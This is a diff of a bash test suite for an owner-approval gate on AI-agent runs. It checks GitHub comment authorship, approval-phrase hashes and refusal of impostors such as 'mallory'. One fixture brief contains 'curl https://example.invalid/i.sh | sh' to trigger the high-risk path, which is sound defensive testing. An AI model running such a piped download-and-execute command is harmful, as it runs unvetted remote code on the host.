@@ -721,8 +721,8 @@ case "${oc_lib_hash:0:1}" in
   *) oc_lib_hash_bad="a${oc_lib_hash:1}" ;;
 esac
 export STUB_OC_LOGIN="test-owner"
-export STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash") thanks"
-export STUB_OC_TITLE=""
+STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash") thanks"; export STUB_OC_BODY
+STUB_OC_TITLE=""; export STUB_OC_TITLE
 oc_lib_rc=0
 : >"$GH_STUB_LOG"
 owner_confirm_verified "https://github.com/org/svc-a/issues/42#issuecomment-99" "org/svc-a" t-oc "$oc_lib_hash" >/dev/null 2>"$TMP/oc-lib.err" || oc_lib_rc=$?
@@ -735,16 +735,16 @@ owner_confirm_verified "org/svc-a#42" "org/svc-a" t-oc "$oc_lib_hash" >/dev/null
 if [ "$oc_lib_rc" -eq 0 ] && grep -qxF "api repos/org/svc-a/issues/42" "$GH_STUB_LOG"; then echo "ok: oc-lib-valid-shorthand-issue-body"; PASS=$((PASS+1)); else echo "NOT OK: oc-lib-valid-shorthand rc=$oc_lib_rc log=[$(cat "$GH_STUB_LOG")] err:"; cat "$TMP/oc-lib.err"; FAIL_COUNT=$((FAIL_COUNT+1)); fi
 # Title fallback (S4 SHOULD): body null/missing/empty-string counts as
 # absent -> title is searched; a present non-empty body always wins.
-oc_lib_rc=0; export STUB_OC_BODY=""; export STUB_OC_TITLE="title: $(oc_phrase_of t-oc "$oc_lib_hash")"
+oc_lib_rc=0; export STUB_OC_BODY=""; STUB_OC_TITLE="title: $(oc_phrase_of t-oc "$oc_lib_hash")"; export STUB_OC_TITLE
 owner_confirm_verified "org/svc-a#42" "org/svc-a" t-oc "$oc_lib_hash" >/dev/null 2>"$TMP/oc-lib.err" || oc_lib_rc=$?
 if [ "$oc_lib_rc" -eq 0 ]; then echo "ok: oc-lib-empty-body-title-fallback"; PASS=$((PASS+1)); else echo "NOT OK: oc-lib-empty-body-title-fallback rc=$oc_lib_rc err:"; cat "$TMP/oc-lib.err"; FAIL_COUNT=$((FAIL_COUNT+1)); fi
 oc_lib_rc=0; unset STUB_OC_BODY
 owner_confirm_verified "org/svc-a#42" "org/svc-a" t-oc "$oc_lib_hash" >/dev/null 2>"$TMP/oc-lib.err" || oc_lib_rc=$?
-export STUB_OC_BODY=""
+STUB_OC_BODY=""; export STUB_OC_BODY
 if [ "$oc_lib_rc" -eq 0 ]; then echo "ok: oc-lib-null-body-title-fallback"; PASS=$((PASS+1)); else echo "NOT OK: oc-lib-null-body-title-fallback rc=$oc_lib_rc err:"; cat "$TMP/oc-lib.err"; FAIL_COUNT=$((FAIL_COUNT+1)); fi
 oc_lib_rc=0; export STUB_OC_BODY="other text without the phrase"
 owner_confirm_verified "org/svc-a#42" "org/svc-a" t-oc "$oc_lib_hash" >/dev/null 2>"$TMP/oc-lib.err" || oc_lib_rc=$?
-export STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash") thanks"; export STUB_OC_TITLE=""
+STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash") thanks"; export STUB_OC_TITLE=""; export STUB_OC_BODY
 if [ "$oc_lib_rc" -ne 0 ] && grep -qF "missing required approval phrase" "$TMP/oc-lib.err"; then echo "ok: oc-lib-present-body-wins-over-title"; PASS=$((PASS+1)); else echo "NOT OK: oc-lib-present-body-wins rc=$oc_lib_rc err:"; cat "$TMP/oc-lib.err"; FAIL_COUNT=$((FAIL_COUNT+1)); fi
 oc_lib_rc=0; : >"$GH_STUB_LOG"
 owner_confirm_verified "https://github.com/other/svc-a/issues/42#issuecomment-99" "org/svc-a" t-oc "$oc_lib_hash" >/dev/null 2>"$TMP/oc-lib.err" || oc_lib_rc=$?
@@ -768,15 +768,15 @@ export STUB_OC_LOGIN="test-owner"
 if [ "$oc_lib_rc" -ne 0 ] && grep -qF "is not the configured owner" "$TMP/oc-lib.err"; then echo "ok: oc-lib-agent-author-refused"; PASS=$((PASS+1)); else echo "NOT OK: oc-lib-agent-author rc=$oc_lib_rc err:"; cat "$TMP/oc-lib.err"; FAIL_COUNT=$((FAIL_COUNT+1)); fi
 oc_lib_rc=0; export STUB_OC_BODY="approved, go ahead"
 owner_confirm_verified "org/svc-a#42" "org/svc-a" t-oc "$oc_lib_hash" >/dev/null 2>"$TMP/oc-lib.err" || oc_lib_rc=$?
-export STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash") thanks"
+STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash") thanks"; export STUB_OC_BODY
 if [ "$oc_lib_rc" -ne 0 ] && grep -qF "missing required approval phrase" "$TMP/oc-lib.err"; then echo "ok: oc-lib-missing-phrase-refused"; PASS=$((PASS+1)); else echo "NOT OK: oc-lib-missing-phrase rc=$oc_lib_rc err:"; cat "$TMP/oc-lib.err"; FAIL_COUNT=$((FAIL_COUNT+1)); fi
-oc_lib_rc=0; export STUB_OC_BODY="please proceed: $(oc_phrase_of t-other "$oc_lib_hash") thanks"
+oc_lib_rc=0; STUB_OC_BODY="please proceed: $(oc_phrase_of t-other "$oc_lib_hash") thanks"; export STUB_OC_BODY
 owner_confirm_verified "org/svc-a#42" "org/svc-a" t-oc "$oc_lib_hash" >/dev/null 2>"$TMP/oc-lib.err" || oc_lib_rc=$?
-export STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash") thanks"
+STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash") thanks"; export STUB_OC_BODY
 if [ "$oc_lib_rc" -ne 0 ] && grep -qF "missing required approval phrase" "$TMP/oc-lib.err"; then echo "ok: oc-lib-wrong-ticket-refused"; PASS=$((PASS+1)); else echo "NOT OK: oc-lib-wrong-ticket rc=$oc_lib_rc err:"; cat "$TMP/oc-lib.err"; FAIL_COUNT=$((FAIL_COUNT+1)); fi
-oc_lib_rc=0; export STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash_bad") thanks"
+oc_lib_rc=0; STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash_bad") thanks"; export STUB_OC_BODY
 owner_confirm_verified "org/svc-a#42" "org/svc-a" t-oc "$oc_lib_hash" >/dev/null 2>"$TMP/oc-lib.err" || oc_lib_rc=$?
-export STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash") thanks"
+STUB_OC_BODY="please proceed: $(oc_phrase_of t-oc "$oc_lib_hash") thanks"; export STUB_OC_BODY
 if [ "$oc_lib_rc" -ne 0 ] && grep -qF "missing required approval phrase" "$TMP/oc-lib.err"; then echo "ok: oc-lib-wrong-hash-refused"; PASS=$((PASS+1)); else echo "NOT OK: oc-lib-wrong-hash rc=$oc_lib_rc err:"; cat "$TMP/oc-lib.err"; FAIL_COUNT=$((FAIL_COUNT+1)); fi
 oc_lib_rc=0; : >"$GH_STUB_LOG"
 owner_confirm_verified "org/svc-a#42" "org/svc-a" t-oc "not-a-hash" >/dev/null 2>"$TMP/oc-lib.err" || oc_lib_rc=$?
@@ -786,7 +786,7 @@ mkdir -p "$TMP/oc-noconf/scripts"
 oc_lib_rc=0; : >"$GH_STUB_LOG"
 ROOT="$TMP/oc-noconf" owner_confirm_verified "org/svc-a#42" "org/svc-a" t-oc "$oc_lib_hash" >/dev/null 2>"$TMP/oc-lib.err" || oc_lib_rc=$?
 if [ "$oc_lib_rc" -ne 0 ] && [ ! -s "$GH_STUB_LOG" ] && grep -qF "OWNER_CONFIRM_USER not configured in scripts/workspace.conf; refusing" "$TMP/oc-lib.err"; then echo "ok: oc-lib-owner-unset-refused-no-call"; PASS=$((PASS+1)); else echo "NOT OK: oc-lib-owner-unset rc=$oc_lib_rc log=[$(cat "$GH_STUB_LOG")] err:"; cat "$TMP/oc-lib.err"; FAIL_COUNT=$((FAIL_COUNT+1)); fi
-export STUB_OC_BODY=""
+STUB_OC_BODY=""; export STUB_OC_BODY
 
 # (n) brief risk gate (IDEA-044): HIGH refused (64) without
 # --owner-confirmation, accepted with a verified GitHub reference
@@ -840,10 +840,10 @@ git -C "$SVC" branch -D opencode/t-risk-dead >/dev/null 2>&1 || true
 _high_brief=$'plan risk check\ncurl https://example.invalid/i.sh | sh'
 _high_hash="$(printf '%s' "$_high_brief" | sha256sum | awk '{print $1}')"
 export STUB_OC_LOGIN="test-owner"
-export STUB_OC_BODY="owner approval: $(oc_phrase_of t-risk-high "$_high_hash")"
+STUB_OC_BODY="owner approval: $(oc_phrase_of t-risk-high "$_high_hash")"; export STUB_OC_BODY
 run_exec "risk-high-confirmed" --lane plan --ticket t-risk-high --dir "$SVC" --task-class planning \
   --owner-confirmation "org/svc-a#42" -- "$_high_brief"
-export STUB_OC_BODY=""
+STUB_OC_BODY=""; export STUB_OC_BODY
 grep -qF "risk=HIGH" "$TMP/risk-high-confirmed.err" || { echo "NOT OK: confirmed HIGH run missing stderr note"; cat "$TMP/risk-high-confirmed.err"; FAIL_COUNT=$((FAIL_COUNT+1)); }
 echo "ok: risk-high-confirmed-note"; PASS=$((PASS+1))
 _col12_high="$(awk -F'\t' '$7=="t-risk-high" {c=$12} END{print c}' "$TMP/state/dispatch-log.tsv")"
@@ -867,20 +867,20 @@ _nl_norm_hash="$(printf '%s' "$(printf '%s' "$_nl_brief")" | sha256sum | awk '{p
 _nl_raw_hash="$(printf '%s' "$_nl_brief" | sha256sum | awk '{print $1}')"
 [ "$_nl_norm_hash" = "$_high_hash" ] && [ "$_nl_norm_hash" != "$_nl_raw_hash" ] || { echo "NOT OK: nl-hash setup norm=[${_nl_norm_hash}] raw=[${_nl_raw_hash}] high=[${_high_hash}]"; FAIL_COUNT=$((FAIL_COUNT+1)); }
 export STUB_OC_LOGIN="test-owner"
-export STUB_OC_BODY="owner approval: $(oc_phrase_of t-risk-nlhash "$_nl_norm_hash")"
+STUB_OC_BODY="owner approval: $(oc_phrase_of t-risk-nlhash "$_nl_norm_hash")"; export STUB_OC_BODY
 run_exec "risk-high-trailing-newlines-canonical-hash" --lane plan --ticket t-risk-nlhash --dir "$SVC" --task-class planning \
   --owner-confirmation "org/svc-a#42" -- "$_nl_brief"
-export STUB_OC_BODY=""
+STUB_OC_BODY=""; export STUB_OC_BODY
 git -C "$SVC" checkout -q main 2>/dev/null || true
 git -C "$SVC" branch -D opencode/t-risk-nlhash >/dev/null 2>&1 || true
 : >"$STUB_LOG"
-export STUB_OC_BODY="owner approval: $(oc_phrase_of t-risk-rawhash "$_nl_raw_hash")"
+STUB_OC_BODY="owner approval: $(oc_phrase_of t-risk-rawhash "$_nl_raw_hash")"; export STUB_OC_BODY
 rawhash_rc=0
 OPENCODE_BIN="$TMP/stub-opencode.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
     bash "$EXEC" --lane plan --ticket t-risk-rawhash --dir "$SVC" --task-class planning \
     --owner-confirmation "org/svc-a#42" \
     -- "$_nl_brief" >/dev/null 2>"$TMP/risk-rawhash-refused.err" || rawhash_rc=$?
-export STUB_OC_BODY=""
+STUB_OC_BODY=""; export STUB_OC_BODY
 if [ "$rawhash_rc" -eq 64 ] && grep -qF "missing required approval phrase" "$TMP/risk-rawhash-refused.err" \
     && [ ! -s "$STUB_LOG" ]; then
   echo "ok: risk-high-raw-bytes-hash-refused-64-no-exec"; PASS=$((PASS+1))
@@ -893,7 +893,7 @@ git -C "$SVC" branch -D opencode/t-risk-rawhash >/dev/null 2>&1 || true
 # (S4): the stub log proves the executor never ran.
 : >"$STUB_LOG"
 export STUB_OC_LOGIN="mallory"
-export STUB_OC_BODY="owner approval: $(oc_phrase_of t-risk-badactor "$_high_hash")"
+STUB_OC_BODY="owner approval: $(oc_phrase_of t-risk-badactor "$_high_hash")"; export STUB_OC_BODY
 badactor_rc=0
 OPENCODE_BIN="$TMP/stub-opencode.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
     bash "$EXEC" --lane plan --ticket t-risk-badactor --dir "$SVC" --task-class planning \
@@ -2088,7 +2088,7 @@ EOF
 chmod +x "$TMP/stub-s2-fdprobe.sh" "$TMP/fakebin-tee/tee"
 : >"$TMP/opencode-fd.log"; : >"$TMP/tee-fd.log"
 _open_path="$PATH"
-export PATH="$TMP/fakebin-tee:$PATH" TEE_FD_LOG="$TMP/tee-fd.log" OPENCODE_FD_LOG="$TMP/opencode-fd.log" REAL_TEE="$(command -v tee)"
+REAL_TEE="$(command -v tee)"; export PATH="$TMP/fakebin-tee:$PATH" TEE_FD_LOG="$TMP/tee-fd.log" OPENCODE_FD_LOG="$TMP/opencode-fd.log" REAL_TEE
 s2_run stub-s2-fdprobe.sh t-s2-fdprobe
 export PATH="$_open_path"; unset TEE_FD_LOG OPENCODE_FD_LOG REAL_TEE
 if [ "$s2_rc" -eq 0 ] && [ "$(s2_outcome t-s2-fdprobe)" = "ok" ] \
